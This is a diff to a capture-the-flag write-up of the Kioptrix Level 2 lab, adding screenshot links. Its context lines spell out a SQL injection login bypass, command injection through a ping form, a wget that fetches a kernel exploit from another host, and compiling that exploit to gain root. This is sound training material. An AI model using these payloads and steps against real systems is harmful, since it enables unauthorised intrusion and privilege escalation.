@@ -34,6 +34,8 @@ sudo arp-scan 192.168.1.0-192.168.1.250
 nmap -p- 192.168.1.119
 ```
 
+![Nmap port scan](kioptrixlv2/ScreenShots/Nmapscan.png)
+
 Identified the target at `192.168.1.119`, with several services open:
 
 | Port | Service |
@@ -64,8 +66,12 @@ Login" page. Testing a classic SQLi bypass payload in the username field:
 'or'1'='1'#
 ```
 
+![Login bypass payload entered](kioptrixlv2/ScreenShots/ip-REmote-system-administration-login.png)
+
 This bypassed the login entirely and landed on a "Basic Administrative Web
 Console" with a feature to "Ping a Machine on the Network."
+
+![Ping console after bypass](kioptrixlv2/ScreenShots/webpage%3A192-168-1-119-the-ping-machine.png)
 
 **Why this worked:** the login query was almost certainly built by
 concatenating the username directly into a SQL `WHERE` clause. The payload
@@ -82,6 +88,8 @@ never actually runs.
 ```
 192.168.1.119; id
 ```
+
+![Command injection confirmed via id](kioptrixlv2/ScreenShots/192-168-1-118-id.png)
 
 Returned the output of `id` alongside the ping results, confirming the
 input field passes straight to a shell command with no sanitization.
@@ -118,8 +126,15 @@ Result: an interactive shell on the target as the web server's user.
 
 ```bash
 lsb_release -a
+```
+
+![lsb_release output](kioptrixlv2/ScreenShots/lsb-release-a.png)
+
+```bash
 uname -a
 ```
+
+![uname output](kioptrixlv2/ScreenShots/uname-a.png)
 
 Identified the target as CentOS 4.5, running Linux kernel 2.6.9, an old
 kernel with known public exploits.
@@ -129,6 +144,8 @@ kernel with known public exploits.
 ```bash
 searchsploit centos 2.6
 ```
+
+![searchsploit results for CentOS 2.6](kioptrixlv2/ScreenShots/searchsploit-centos-2-6.png)
 
 Returned a list of matching exploits for this kernel/OS combination. Given
 the class walkthrough's direction, the exploit at `linux/local/9545.c` was
@@ -163,6 +180,8 @@ fixed it:
 wget http://192.168.1.1/9545.c
 ```
 
+![Successful wget of the exploit](kioptrixlv2/ScreenShots/wget-http%3A-192.168.1.1.9545.png)
+
 This succeeded. Trying to run the file directly, before compiling it,
 was the next mistake:
 
@@ -184,6 +203,8 @@ chmod +x 9545.c
 ./9545.c
 ```
 
+![chmod +x and failed direct execution attempt](kioptrixlv2/ScreenShots/chmod-+x.png)
+
 ```
 ./9545.c: line 1: /bin: is a directory
 ./9545.c: line 2: syntax error near unexpected token `('
@@ -200,9 +221,16 @@ before it could run.
 
 ```bash
 which gcc
+```
+
+![Confirming gcc is available](kioptrixlv2/ScreenShots/which-gcc.png)
+
+```bash
 gcc 9545.c -o notmalware
 ./notmalware
 ```
+
+![Compiling and running, root shell obtained](kioptrixlv2/ScreenShots/gcc-9545.c-o-notmalware.png)
 
 Checking `which gcc` first confirmed a compiler was actually available on
 the target before trying to use one. Compiling against the target's own
